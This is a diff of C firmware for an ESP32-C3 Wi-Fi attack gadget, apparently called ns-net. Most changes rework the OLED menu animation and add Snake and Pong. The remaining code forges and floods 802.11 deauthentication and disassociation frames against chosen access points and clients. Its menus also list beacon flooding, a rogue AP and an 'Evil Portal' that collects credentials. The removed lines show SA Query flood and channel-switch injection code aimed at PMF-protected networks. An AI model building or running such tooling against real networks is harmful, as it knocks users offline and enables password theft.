@@ -64,7 +64,7 @@ static void oled_init(void){
     };
     i2c_param_config(I2C_NUM_0,&cfg);
     i2c_driver_install(I2C_NUM_0,I2C_MODE_MASTER,0,0,0);
-    vTaskDelay(pdMS_TO_TICKS(50));
+    vTaskDelay(pdMS_TO_TICKS(5));
     uint8_t s[]={0xAE,0xD5,0x80,0xA8,0x3F,0xD3,0x00,0x40,
                  0x8D,0x14,0x20,0x00,0xA1,0xC8,0xDA,0x12,
                  0x81,0xCF,0xD9,0xF1,0xDB,0x40,0xA4,0xA6,0xAF};
@@ -155,49 +155,62 @@ static void ostr_si(int x,int y,const char *s,int sc,bool inv){
 }
 
 /* ═══ MATRIX ═══ */
-#define MAT_COLS 32
+#define MAT_COLS 42
 #define MAT_H    64
 static uint8_t mat_y[MAT_COLS];
 static uint8_t mat_spd[MAT_COLS];
 static uint8_t mat_len[MAT_COLS];
 static uint8_t mat_chr[MAT_COLS];
+static uint8_t mat_mut[MAT_COLS]; /* mutation counter */
 static void mat_init(void){
     for(int i=0;i<MAT_COLS;i++){
         mat_y[i]=esp_random()%MAT_H;
-        mat_spd[i]=1+(esp_random()%3);
-        mat_len[i]=5+(esp_random()%10);
-        mat_chr[i]=0x30+(esp_random()%40);
+        mat_spd[i]=1+(esp_random()%4);
+        mat_len[i]=8+(esp_random()%14);
+        mat_chr[i]=0x21+(esp_random()%60);
+        mat_mut[i]=esp_random()%8;
     }
 }
 static void mat_step(void){
     for(int i=0;i<MAT_COLS;i++){
         mat_y[i]+=mat_spd[i];
+        /* randomly mutate a char in the trail */
+        if((esp_random()&7)==0) mat_chr[i]=0x21+(esp_random()%60);
+        mat_mut[i]++;
         if(mat_y[i]>MAT_H+mat_len[i]){
             mat_y[i]=0;
-            mat_spd[i]=1+(esp_random()%3);
-            mat_len[i]=5+(esp_random()%10);
-            mat_chr[i]=0x30+(esp_random()%40);
+            mat_spd[i]=1+(esp_random()%4);
+            mat_len[i]=8+(esp_random()%14);
+            mat_chr[i]=0x21+(esp_random()%60);
+            mat_mut[i]=0;
         }
     }
 }
 static void mat_draw(void){
     for(int c=0;c<MAT_COLS;c++){
-        int x=(c*4)+1;
+        int x=(c*3)+1;
+        if(x+1>=128) continue;
         for(int r=0;r<mat_len[c];r++){
             int y=(int)mat_y[c]-r;
             if(y<0||y>=MAT_H) continue;
-            uint8_t br;
-            if(r==0)     br=1;
-            else if(r<3) br=1;
-            else if(r<7) br=(r&1);
-            else         br=0;
-            if(br){
-                uint8_t g=mat_chr[c]^(r*13);
-                opx(x,   y, (g>>0)&1);
-                opx(x+1, y, (g>>1)&1);
-                opx(x+2, y, (g>>2)&1);
+            uint8_t g=(mat_chr[c]^(r*17+mat_mut[c]*3));
+            if(r==0){
+                /* bright head — full 2px wide */
                 opx(x,   y, 1);
                 opx(x+1, y, 1);
+            } else if(r<4){
+                /* hot trail */
+                opx(x,   y, (g>>0)&1);
+                opx(x+1, y, (g>>1)&1);
+            } else if(r<9){
+                /* mid fade — dither by row */
+                if(r&1){
+                    opx(x,   y, (g>>2)&1);
+                    opx(x+1, y, (g>>3)&1);
+                }
+            } else {
+                /* dim tail — sparse */
+                if((r+c)%3==0) opx(x, y, (g>>4)&1);
             }
         }
     }
@@ -213,52 +226,56 @@ static bool  anim_active=false;
 #define ANIM_DURATION_MS 550
 
 static void draw_wheel(const char **items,int count,const char *title){
-    ostr_si(2,0,title,1,false);
-    char buf[24]; snprintf(buf,sizeof(buf),"%d/%d",sel_idx+1,count);
-    ostr_si(100,0,buf,1,false);
+    /* title left, counter right */
+    ostr_si(2,1,title,1,false);
+    char buf[16]; snprintf(buf,sizeof(buf),"%d/%d",sel_idx+1,count);
+    ostr_si(128-strlen(buf)*6-2,1,buf,1,false);
     ohline(9);
 
     float anim = sel_anim;
     for(int i=0;i<count;i++){
         float rel = (float)i - anim;
-        if(rel < -2.5f || rel > 2.5f) continue;
-
-        int y = 32 + (int)(rel * 18.0f);
-        if(y < 12 || y > 56) continue;
+        if(rel < -2.8f || rel > 2.8f) continue;
 
         float dist = fabsf(rel);
-        bool is_sel = (dist < 0.55f);
+        bool is_sel = (dist < 0.45f);
+
+        /* perspective: selected=center, others shrink toward edges */
+        float scale = 1.0f - dist * 0.18f;
+        if(scale < 0.5f) scale = 0.5f;
+        int y = 32 + (int)(rel * 16.0f);
+        if(y < 10 || y > 58) continue;
 
         if(is_sel){
-            /* Highlight is now 19 pixels tall (was 18) */
-            orect(0, y-4, 128, 19, 1); 
-            
-            char selbuf[14]; 
-            snprintf(selbuf, sizeof(selbuf), "%.9s", items[i]);
-            int w = strlen(selbuf) * 12; 
-            int x = (128 - w) / 2;
-            if(x < 0) x = 0;
-            
-            ostr_si(x, y, selbuf, 2, true);
+            /* full-width highlight bar */
+            orect(0, y-5, 128, 17, 1);
+            /* chevrons */
+            opx(2,y+2,1); opx(3,y+1,1); opx(3,y+3,1);
+            opx(124,y+2,1); opx(123,y+1,1); opx(123,y+3,1);
+            char selbuf[11];
+            snprintf(selbuf,sizeof(selbuf),"%.9s",items[i]);
+            int w=strlen(selbuf)*12;
+            int x=(128-w)/2; if(x<8) x=8;
+            ostr_si(x,y-3,selbuf,2,true);
         } else {
-            int xoff = (int)(dist * dist * 3.0f); 
-            int xpad = 6 + xoff;
-            char tmp[24]; snprintf(tmp, sizeof(tmp), "%.18s", items[i]);
-            int w = strlen(tmp) * 6;
-            int x = (128 - w) / 2 + xoff; 
-            if(x < xpad) x = xpad;
-            if(x + w > 128 - xpad) x = 128 - xpad - w;
-            ostr_si(x, y, tmp, 1, false);
-
-            int tick = 3 - (int)dist;
-            if(tick > 0){
-                for(int t=0;t<tick;t++){
-                    opx(2+t*3, y+3, 1);
-                    opx(125-t*3, y+3, 1);
-                }
+            /* fade unselected by distance */
+            char tmp[22]; snprintf(tmp,sizeof(tmp),"%.18s",items[i]);
+            int w=strlen(tmp)*6;
+            /* indent items by distance for depth effect */
+            int indent=(int)(dist*dist*8.0f);
+            int x=(128-w)/2;
+            if(x<8+indent) x=8+indent;
+            /* only draw if dist<2 to keep it clean */
+            if(dist<2.0f) ostr_si(x,y-3,tmp,1,false);
+            /* small dot markers near selected */
+            if(dist<1.5f){
+                int dy=y-3+3;
+                opx(4,dy,1); opx(123,dy,1);
             }
         }
     }
+    /* bottom line */
+    ohline(63);
 }
 
 static void draw_list(const char **items,int count,const char *title){
@@ -284,19 +301,19 @@ static void draw_list(const char **items,int count,const char *title){
 }
 
 /* ═══ WIFI ═══ */
-
-
 typedef struct {
     char    ssid[SSID_LEN];
     uint8_t bssid[6];
     uint8_t ch;
     int8_t  rssi;
     wifi_auth_mode_t authmode;
-    uint8_t pmf; /* 0=none 1=capable 2=required */
+    uint8_t pmf;
 } ap_t;
 typedef struct {
     uint8_t mac[6];
     int8_t  rssi;
+    wifi_auth_mode_t authmode;
+    uint8_t pmf;
     char    name[12];
 } client_t;
 
@@ -310,7 +327,6 @@ static esp_netif_t *ap_netif = NULL;
 static volatile bool dns_run = false;
 static TaskHandle_t dns_h = NULL;
 static void promisc_rx(void *buf, wifi_promiscuous_pkt_type_t type) { (void)buf; (void)type; }
-
 
 static uint8_t deauth_pkt[26]={
     0xC0,0x00,0x3A,0x01,
@@ -383,7 +399,7 @@ static const char *oui_name(const uint8_t *m){
     return NULL;
 }
 
-typedef enum { ATK_NONE=0, ATK_DEAUTH_AP, ATK_SA_QUERY, ATK_CSA, ATK_DEAUTH_CLIENT, ATK_DEAUTH_ALL, ATK_BEACON_SPAM, ATK_ROGUE_AP } atk_t;
+typedef enum { ATK_NONE=0, ATK_DEAUTH_AP, ATK_SA_QUERY, ATK_DEAUTH_CLIENT, ATK_DEAUTH_ALL, ATK_BEACON_SPAM, ATK_ROGUE_AP } atk_t;
 static atk_t   atk_mode=ATK_NONE;
 static volatile bool atk_active=false;
 static volatile uint32_t atk_sent=0;
@@ -429,18 +445,6 @@ static void send_deauth_client(int ap,const uint8_t *mac){
     }
 }
 
-
-/* SA Query flood — works against PMF-protected clients
-   Clients must respond to each SA Query; flooding overwhelms them */
-
-
-/* CSA beacon — tells clients to switch to a dead channel
-   Many PMF implementations don't verify CSA frames */
-
-
-
-
-
 static void attack_task(void *arg){
     while(1){
         if(!atk_active){vTaskDelay(pdMS_TO_TICKS(100));continue;}
@@ -466,83 +470,15 @@ static void attack_task(void *arg){
             vTaskDelay(pdMS_TO_TICKS(10));
             
         } else if(atk_mode==ATK_SA_QUERY){
-            /* Advanced Deauth: throws everything at the target AP */
             esp_wifi_set_promiscuous(true);
             esp_wifi_set_channel(aps[atk_ap].ch,WIFI_SECOND_CHAN_NONE);
             vTaskDelay(pdMS_TO_TICKS(2));
-
-            /* 1. Standard broadcast deauth (DA=bcast, SA=AP, BSSID=AP) */
-            uint8_t pkt[26]={0xC0,0x00,0x3A,0x01,
-                0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,
-                0x00,0x00,0x00,0x00,0x00,0x00,
-                0x00,0x00,0x00,0x00,0x00,0x00,
-                0x00,0x00,0x07,0x00};
+            uint8_t pkt[26]={0xC0,0x00,0x3A,0x01,0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,0,0,0,0,0,0,0,0,0,0,0,0,0,0,0x07,0x00};
             memcpy(pkt+10,aps[atk_ap].bssid,6);
             memcpy(pkt+16,aps[atk_ap].bssid,6);
-            for(int j=0;j<32;j++){
-                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false);
-                if(e==ESP_OK) atk_sent++;
-                vTaskDelay(pdMS_TO_TICKS(1));
-            }
-
-            /* 2. Disassoc broadcast (FC=0xA0 reason=8) */
+            for(int j=0;j<32;j++){ esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false); if(e==ESP_OK) atk_sent++; vTaskDelay(pdMS_TO_TICKS(2)); }
             pkt[0]=0xA0; pkt[24]=0x08;
-            for(int j=0;j<32;j++){
-                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false);
-                if(e==ESP_OK) atk_sent++;
-                vTaskDelay(pdMS_TO_TICKS(1));
-            }
-            pkt[0]=0xC0; pkt[24]=0x07;
-
-            /* 3. Reverse direction: DA=AP, SA=bcast, BSSID=AP */
-            memcpy(pkt+4,aps[atk_ap].bssid,6);
-            memcpy(pkt+10,(uint8_t[]){0xFF,0xFF,0xFF,0xFF,0xFF,0xFF},6);
-            for(int j=0;j<32;j++){
-                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false);
-                if(e==ESP_OK) atk_sent++;
-                vTaskDelay(pdMS_TO_TICKS(1));
-            }
-
-            /* 4. SA Query flood (some devices process these in SW and get overwhelmed) */
-            uint8_t sa[26]={0xC4,0x00,0x3A,0x01,
-                0xFF,0xFF,0xFF,0xFF,0xFF,0xFF,
-                0x00,0x00,0x00,0x00,0x00,0x00,
-                0x00,0x00,0x00,0x00,0x00,0x00,
-                0x00,0x00,0x08,0x00};
-            memcpy(sa+10,aps[atk_ap].bssid,6);
-            memcpy(sa+16,aps[atk_ap].bssid,6);
-            for(int j=0;j<32;j++){
-                sa[22]=(uint8_t)(esp_random()&0xFF);
-                sa[23]=(uint8_t)(esp_random()&0xFF);
-                esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,sa,26,false);
-                if(e==ESP_OK) atk_sent++;
-                vTaskDelay(pdMS_TO_TICKS(1));
-            }
-
-            /* 5. CSA beacon: tell clients to move to a dead channel */
-            uint8_t dead_ch=(aps[atk_ap].ch<=6)?13:1;
-            uint8_t csa[64]={0};
-            int ci=0;
-            csa[ci++]=0x80;csa[ci++]=0x00; /* beacon FC */
-            csa[ci++]=0x00;csa[ci++]=0x00;
-            for(int j=0;j<6;j++) csa[ci++]=0xFF;        /* DA */
-            for(int j=0;j<6;j++) csa[ci++]=aps[atk_ap].bssid[j]; /* SA */
-            for(int j=0;j<6;j++) csa[ci++]=aps[atk_ap].bssid[j]; /* BSSID */
-            csa[ci++]=0;csa[ci++]=0;                    /* seq */
-            for(int j=0;j<8;j++) csa[ci++]=0;           /* timestamp */
-            csa[ci++]=0x64;csa[ci++]=0x00;              /* interval */
-            csa[ci++]=0x01;csa[ci++]=0x04;              /* capability */
-            csa[ci++]=0x00;csa[ci++]=0x00;              /* SSID (empty) */
-            csa[ci++]=0x03;csa[ci++]=0x01;csa[ci++]=aps[atk_ap].ch; /* DS param */
-            csa[ci++]=0x25;csa[ci++]=0x03;              /* CSA IE tag=37 len=3 */
-            csa[ci++]=0x01;                              /* mode=1 stop TX */
-            csa[ci++]=dead_ch;                          /* new channel */
-            csa[ci++]=0x01;                              /* switch count */
-            for(int j=0;j<5;j++){
-                esp_wifi_80211_tx(WIFI_IF_STA,csa,ci,false);
-                atk_sent++;
-                vTaskDelay(pdMS_TO_TICKS(5));
-            }
+            for(int j=0;j<32;j++){ esp_err_t e=esp_wifi_80211_tx(WIFI_IF_STA,pkt,26,false); if(e==ESP_OK) atk_sent++; vTaskDelay(pdMS_TO_TICKS(2)); }
         } else if(atk_mode==ATK_BEACON_SPAM){
             esp_wifi_set_promiscuous(true);
             static const uint8_t chans[]={1,6,11,3,9,2,7,4,10,5,8};
@@ -811,15 +747,10 @@ static void do_scan(void){
     for(int i=0;i<ap_count;i++){
         memcpy(aps[i].ssid,rec[i].ssid,SSID_LEN);
         memcpy(aps[i].bssid,rec[i].bssid,6);
-        aps[i].ch=rec[i].primary;aps[i].rssi=rec[i].rssi;aps[i].authmode=rec[i].authmode;aps[i].authmode=rec[i].authmode;
-        /* Derive PMF estimate from authmode:
-           WPA3 = PMF required (2), WPA2/WPA3 mixed = capable (1), WPA2/WPA1/Open = none (0) */
-        if(rec[i].authmode==WIFI_AUTH_WPA3_PSK || rec[i].authmode==WIFI_AUTH_WPA3_ENT_192)
-            aps[i].pmf=2;
-        else if(rec[i].authmode==WIFI_AUTH_WPA2_WPA3_PSK)
-            aps[i].pmf=1;
-        else
-            aps[i].pmf=0;
+        aps[i].ch=rec[i].primary;aps[i].rssi=rec[i].rssi;aps[i].authmode=rec[i].authmode;
+        if(rec[i].authmode==WIFI_AUTH_WPA3_PSK||rec[i].authmode==WIFI_AUTH_WPA3_ENT_192) aps[i].pmf=2;
+        else if(rec[i].authmode==WIFI_AUTH_WPA2_WPA3_PSK) aps[i].pmf=1;
+        else aps[i].pmf=0;
     }
     xSemaphoreGive(wifi_mtx);
     rebuild_ap_names();
@@ -848,11 +779,26 @@ static volatile job_t job_req=JOB_NONE;
 static volatile bool  job_done=false;
 static void bg_task(void *arg){
     while(1){
-        if(job_req==JOB_NONE){ vTaskDelay(pdMS_TO_TICKS(50)); continue; }
+        if(job_req==JOB_NONE){ vTaskDelay(pdMS_TO_TICKS(5)); continue; }
         job_t j=job_req; job_req=JOB_NONE;
         if(j==JOB_SCAN) do_scan();
         else if(j==JOB_START_AP) start_evil_portal(evil_ssid);
         else if(j==JOB_STOP_AP) stop_evil_portal();
+        else if(j==JOB_ADV_SCAN){
+            snif_count=0;
+            esp_wifi_set_promiscuous(true);
+            esp_wifi_set_promiscuous_rx_cb(snif_cb);
+            esp_wifi_set_channel(aps[atk_ap].ch,WIFI_SECOND_CHAN_NONE);
+            vTaskDelay(pdMS_TO_TICKS(3000));
+            esp_wifi_set_promiscuous_rx_cb(promisc_rx);
+            client_count=0;
+            for(int i=0;i<snif_count && i<MAX_CLIENTS;i++){
+                memcpy(clients[i].mac,snif_buf[i].src,6);
+                clients[i].rssi=snif_buf[i].rssi;
+                client_count++;
+            }
+            rebuild_client_names();
+        }
         else if(j==JOB_SNIFF){
             snif_count=0;
             esp_wifi_set_promiscuous(true);
@@ -875,22 +821,28 @@ static void bg_task(void *arg){
 typedef enum {
     SCR_HOME, SCR_DEAUTH_MENU, SCR_SCAN, SCR_AP_LIST, SCR_CLIENT_SCAN,
     SCR_CLIENT_LIST, SCR_DEAUTH_RUN, SCR_BEACON_RUN,
-    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN, SCR_TOOLS_MENU, SCR_TOOLS_DEAUTH_CHECK, SCR_TOOLS_PMF_CHECK, SCR_PMF_ATTACK_MENU, SCR_TOOLS_ADV_SCAN,
+    SCR_EVIL_MENU, SCR_EVIL_SSID, SCR_EVIL_PAGE, SCR_EVIL_START, SCR_EVIL_RUN, SCR_EVIL_VIEW, SCR_EVIL_RESET, SCR_ROGUE_RUN,
+    SCR_TOOLS_MENU, SCR_TOOLS_AP_INFO, SCR_TOOLS_ADV_SCAN,
+    SCR_WIFI_MENU,
+    SCR_BLE_MENU,
+    SCR_GAMES_MENU, SCR_GAME_SNAKE, SCR_GAME_PONG,
+    SCR_ABOUT,
 } scr_t;
 
 static scr_t scr=SCR_HOME;
-static const char *home_items[]={"Deauth","Scan Tools","Beacon Flood","Evil Portal","Rogue AP"};
-#define HOME_N 5
+static const char *home_items[]={"WiFi","BLE","Games","About"};
+#define HOME_N 4
+static const char *wifi_items[]={"Deauth","Scan Tools","Beacon Flood","Evil Portal","Rogue AP"};
+#define WIFI_N 5
+static const char *games_items[]={"Snake","Pong"};
+#define GAMES_N 2
 static const char *deauth_items[]={"Deauth AP","Deauth Client","Deauth All","Adv Deauth"};
 #define DEAUTH_N 4
 static const char *evil_items[]={"Pick SSID","Pick Page","Start Portal","View Creds","Reset Creds"};
 #define EVIL_N 5
 
-static const char *tools_items[]={"Scan APs","AP Info","Advanced Scan"};
-#define TOOLS_N 3
-
-static const char *pmf_atk_items[]={"SA Query Flood","CSA Inject"};
-#define PMF_ATK_N 2
+static const char *tools_items[]={"AP Info","Advanced Scan"};
+#define TOOLS_N 2
 
 static int pending_action=0;   
 static int pending_deauth=0;
@@ -976,134 +928,322 @@ static void ui_task(void *arg){
             if(sel){
                 pending_action=sel_idx;
                 sel_idx=0; sel_anim=0; anim_active=false;
-                if(pending_action==0) {
-                    scr=SCR_DEAUTH_MENU;
+                if(pending_action==0){
+                    scr=SCR_WIFI_MENU;
                 } else if(pending_action==1){
-                    scr=SCR_TOOLS_MENU;
+                    scr=SCR_BLE_MENU;
                 } else if(pending_action==2){
-                    atk_sent=0; beacon_idx=0;
-                    atk_mode=ATK_BEACON_SPAM; atk_active=true;
-                    scr=SCR_BEACON_RUN;
-                } else if(pending_action==3) {
-                    scr=SCR_EVIL_MENU;
-                } else if(pending_action==4) {
-                    job_req=JOB_SCAN; job_done=false;
-                    scr=SCR_SCAN;
+                    scr=SCR_GAMES_MENU;
+                } else if(pending_action==3){
+                    scr=SCR_ABOUT;
                 }
             }
             break;
 
-        case SCR_PMF_ATTACK_MENU:{
-            draw_list(pmf_atk_items,PMF_ATK_N,"PMF Attack");
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_DEAUTH_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
-            if(dn && sel_idx<PMF_ATK_N-1) sel_idx++;
+        case SCR_WIFI_MENU:
+            draw_wheel(wifi_items,WIFI_N,"WiFi");
+            if(up){ if(sel_idx>0) sel_idx--; }
+            if(dn && sel_idx<WIFI_N-1) sel_idx++;
             if(sel){
-                atk_sent=0;
-                if(sel_idx==0){ atk_mode=ATK_SA_QUERY; }
-                else           { atk_mode=ATK_CSA; }
-                atk_active=true;
-                scr=SCR_DEAUTH_RUN; /* reuse deauth run screen for counter */
+                pending_action=sel_idx;
+                sel_idx=0; sel_anim=0; anim_active=false;
+                if(pending_action==0) scr=SCR_DEAUTH_MENU;
+                else if(pending_action==1) scr=SCR_TOOLS_MENU;
+                else if(pending_action==2){ atk_sent=0; beacon_idx=0; atk_mode=ATK_BEACON_SPAM; atk_active=true; scr=SCR_BEACON_RUN; }
+                else if(pending_action==3) scr=SCR_EVIL_MENU;
+                else if(pending_action==4){ job_req=JOB_SCAN; job_done=false; scr=SCR_SCAN; }
+            }
+            if(up && sel_idx==0){ scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_BLE_MENU:
+            titlebar("BLE");
+            ostr_si(4,20,"Coming Soon",1,false);
+            ostr_si(4,32,"BLE tools",1,false);
+            ostr_si(4,44,"in next update",1,false);
+            if(sel||up){ scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_ABOUT:
+            titlebar("About");
+            ostr_si(2,12,"ns-net v0.8",1,false);
+            ostr_si(2,22,"ESP32-C3 pentest",1,false);
+            ostr_si(2,32,"github.com/fsrvr",1,false);
+            ostr_si(2,42,"MIT License",1,false);
+            ostr_si(2,52,"OK = back",1,false);
+            if(sel){ scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; }
+            break;
+
+        case SCR_GAMES_MENU:
+            draw_list(games_items,GAMES_N,"Games");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            if(dn && sel_idx<GAMES_N-1) sel_idx++;
+            if(sel){
+                if(sel_idx==0) scr=SCR_GAME_SNAKE;
+                else scr=SCR_GAME_PONG;
                 sel_idx=0; sel_anim=0; anim_active=false;
             }
+            break;
+
+        case SCR_GAME_SNAKE:{
+            /* Controls: UP=turn left  DN=turn right  SEL=quit
+               Snake always moves forward — you just steer */
+            /* dirs: 0=up 1=right 2=down 3=left */
+            static int sx[64],sy[64];
+            static int slen=0,sdir=0,snextdir=0;
+            static int sfoodx=0,sfoody=0,sdead=0,sscore=0;
+            static uint32_t slast=0;
+            static bool sstarted=false;
+
+            /* exit */
+            if(sel){ slen=0; sstarted=false; scr=SCR_GAMES_MENU; sel_idx=0; sel_anim=0; anim_active=false; break; }
+
+            /* init / restart */
+            if(slen==0){
+                for(int i=0;i<5;i++){sx[i]=64-i*4;sy[i]=32;}
+                slen=5; sdir=1; snextdir=1; sdead=0; sscore=0; sstarted=false;
+                sfoodx=20+(esp_random()%90);
+                sfoody=14+(esp_random()%38);
+                slast=now;
+            }
+
+            /* turn left/right relative to heading */
+            if(up)  snextdir=(sdir+3)%4; /* turn left */
+            if(dn)  snextdir=(sdir+1)%4; /* turn right */
+
+            /* start screen */
+            if(!sstarted){
+                ohline(9);
+                ostr_si(2,1,"Snake",1,false);
+                /* draw snake preview */
+                for(int i=0;i<slen;i++) orect(sx[i],sy[i],3,3,1);
+                orect(sfoodx,sfoody,3,3,1);
+                ohline(10); ohline(63);
+                for(int y=10;y<64;y++){opx(0,y,1);opx(127,y,1);}
+                ostr_si(16,20,"UP = turn left",1,false);
+                ostr_si(16,30,"DN = turn right",1,false);
+                ostr_si(16,40,"(snake auto-moves)",1,false);
+                ostr_si(22,52,"any btn = start",1,false);
+                if(up||dn) sstarted=true;
+                break;
+            }
+
+            if(sdead){
+                ohline(9);
+                ostr_si(2,1,"Snake",1,false);
+                ohline(10); ohline(63);
+                for(int y=10;y<64;y++){opx(0,y,1);opx(127,y,1);}
+                /* draw final snake */
+                for(int i=0;i<slen;i++) orect(sx[i],sy[i],3,3,1);
+                /* dark overlay text */
+                ostr_si(20,18,"GAME OVER",1,false);
+                char sb[16];snprintf(sb,sizeof(sb),"Score: %d",sscore);
+                ostr_si(36,30,sb,1,false);
+                ostr_si(8,42,"UP/DN = restart",1,false);
+                ostr_si(16,52,"OK = quit",1,false);
+                if(up||dn){slen=0;sstarted=false;}
+                break;
+            }
+
+            /* step */
+            uint32_t speed=(sscore<5)?160u:(sscore<10)?130u:(sscore<20)?100u:70u;
+            if(now-slast>speed){
+                slast=now;
+                sdir=snextdir;
+                int nx=sx[0],ny=sy[0];
+                if(sdir==0)      ny-=3;
+                else if(sdir==1) nx+=3;
+                else if(sdir==2) ny+=3;
+                else             nx-=3;
+                /* wall death */
+                if(nx<2||nx>122||ny<12||ny>60){sdead=1;}
+                else{
+                    for(int i=1;i<slen;i++){
+                        if(abs(sx[i]-nx)<3&&abs(sy[i]-ny)<3){sdead=1;break;}
+                    }
+                }
+                if(!sdead){
+                    if(abs(nx-sfoodx)<4&&abs(ny-sfoody)<4){
+                        sscore++;
+                        if(slen<63) slen++;
+                        sfoodx=4+(esp_random()%116);
+                        sfoody=13+(esp_random()%40);
+                    }
+                    for(int i=slen-1;i>0;i--){sx[i]=sx[i-1];sy[i]=sy[i-1];}
+                    sx[0]=nx;sy[0]=ny;
+                }
+            }
+
+            /* draw */
+            ohline(9);
+            char sh[16];snprintf(sh,sizeof(sh),"Snake  %d",sscore);
+            ostr_si(2,1,sh,1,false);
+            ohline(10); ohline(63);
+            for(int y=10;y<64;y++){opx(0,y,1);opx(127,y,1);}
+            /* food: solid dot with halo */
+            opx(sfoodx+1,sfoody,1);opx(sfoodx,sfoody+1,1);
+            opx(sfoodx+2,sfoody+1,1);opx(sfoodx+1,sfoody+2,1);
+            opx(sfoodx+1,sfoody+1,1);
+            /* snake: solid head, dithered body */
+            for(int i=0;i<slen;i++){
+                if(i==0){
+                    orect(sx[i],sy[i],4,4,1);
+                } else if((i&1)==0){
+                    orect(sx[i],sy[i],3,3,1);
+                } else {
+                    opx(sx[i],sy[i],1);
+                    opx(sx[i]+2,sy[i],1);
+                    opx(sx[i]+1,sy[i]+1,1);
+                    opx(sx[i],sy[i]+2,1);
+                    opx(sx[i]+2,sy[i]+2,1);
+                }
+            }
+            break;
+        }
+
+        case SCR_GAME_PONG:{
+            static int ppy=24,apy=24;
+            static int bx=64,by=36,bvx=2,bvy=1;
+            static int pscore=0,ascore=0;
+            static uint32_t plast=0;
+            static bool pinit=false;
+            #define PPAD 14
+            #define PTOP 10
+            #define PBOT 63
+
+            if(!pinit){
+                ppy=24;apy=24;bx=64;by=36;
+                bvx=2;bvy=1;pscore=0;ascore=0;
+                pinit=true;plast=now;
+            }
+
+            /* exit */
+            if(sel){ pinit=false; scr=SCR_GAMES_MENU; sel_idx=0; sel_anim=0; anim_active=false; break; }
+
+            /* player paddle */
+            if(up && ppy>PTOP+2) ppy-=3;
+            if(dn && ppy<PBOT-PPAD-2) ppy+=3;
+
+            /* physics step every 20ms */
+            if(now-plast>20){
+                plast=now;
+                bx+=bvx; by+=bvy;
+
+                /* top/bottom */
+                if(by<=PTOP+1){ by=PTOP+1; bvy=-bvy; }
+                if(by>=PBOT-2){ by=PBOT-2; bvy=-bvy; }
+
+                /* player paddle x=4 */
+                if(bvx<0 && bx<=7 && by>=ppy && by<=ppy+PPAD){
+                    bvx=2+(pscore/3); bvy+=((by-(ppy+PPAD/2))>0)?1:-1;
+                    if(bvy>3){bvy=3;} if(bvy<-3){bvy=-3;}
+                    bx=8;
+                }
+
+                /* ai paddle x=119 — gets faster with score */
+                int aispeed=2+(ascore/2); if(aispeed>4) aispeed=4;
+                if(apy+PPAD/2 < by) apy+=aispeed;
+                else if(apy+PPAD/2 > by) apy-=aispeed;
+                if(apy<PTOP+1) apy=PTOP+1;
+                if(apy>PBOT-PPAD-1) apy=PBOT-PPAD-1;
+                if(bvx>0 && bx>=118 && by>=apy && by<=apy+PPAD){
+                    bvx=-(2+(ascore/3)); bvy+=((by-(apy+PPAD/2))>0)?1:-1;
+                    if(bvy>3){bvy=3;} if(bvy<-3){bvy=-3;}
+                    bx=117;
+                }
+
+                /* score */
+                if(bx<0){ ascore++; bx=64;by=36;bvx=2;bvy=(esp_random()&1)?1:-1; }
+                if(bx>127){ pscore++; bx=64;by=36;bvx=-2;bvy=(esp_random()&1)?1:-1; }
+            }
+
+            /* draw */
+            ohline(9);
+            char ps[16];snprintf(ps,sizeof(ps),"%d  Pong  %d",pscore,ascore);
+            ostr_si(16,1,ps,1,false);
+            ohline(10);
+            /* center dashes */
+            for(int y=12;y<64;y+=5) opx(63,y,1);
+            /* paddles */
+            orect(4,ppy,3,PPAD,1);
+            orect(121,apy,3,PPAD,1);
+            /* ball */
+            orect(bx-1,by-1,3,3,1);
+            ostr_si(16,52,"OK=quit",1,false);
             break;
         }
 
         case SCR_TOOLS_MENU:
-            draw_list(tools_items, TOOLS_N, "Scan Tools");
-            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_HOME; sel_idx=0; sel_anim=0; anim_active=false; } }
+            draw_list(tools_items,TOOLS_N,"Scan Tools");
+            if(up){ if(sel_idx>0) sel_idx--; else { scr=SCR_WIFI_MENU; sel_idx=0; sel_anim=0; anim_active=false; } }
             if(dn && sel_idx<TOOLS_N-1) sel_idx++;
             if(sel){
                 if(sel_idx==0){
-                    pending_action=99;
+                    pending_action=1;
                     job_req=JOB_SCAN; job_done=false;
                     scr=SCR_SCAN;
                 } else if(sel_idx==1){
-                    pending_action=4;
-                    job_req=JOB_SCAN; job_done=false;
-                    scr=SCR_SCAN;
-                } else if(sel_idx==2){
-                    pending_action=6;
-                    job_req=JOB_SCAN; job_done=false;
-                    scr=SCR_SCAN;
+                    atk_ap=0;
+                    job_req=JOB_ADV_SCAN; job_done=false;
+                    scr=SCR_TOOLS_ADV_SCAN;
                 }
                 sel_idx=0; sel_anim=0; anim_active=false;
             }
             break;
 
-                case SCR_TOOLS_DEAUTH_CHECK: {
+        case SCR_TOOLS_AP_INFO:{
             titlebar("AP Info");
-            if(ap_count == 0) {
-                ostr_si(4, 24, "No APs found", 1, false);
+            if(ap_count==0){
+                ostr_si(4,24,"No APs found",1,false);
             } else {
                 char buf[24];
-                snprintf(buf, sizeof(buf), "%.13s", aps[sel_idx].ssid);
-                ostr_si(2, 10, buf, 1, false);
-                /* MAC address */
-                snprintf(buf, sizeof(buf), "%02X:%02X:%02X:%02X:%02X:%02X",
+                snprintf(buf,sizeof(buf),"%.13s",aps[sel_idx].ssid);
+                ostr_si(2,10,buf,1,false);
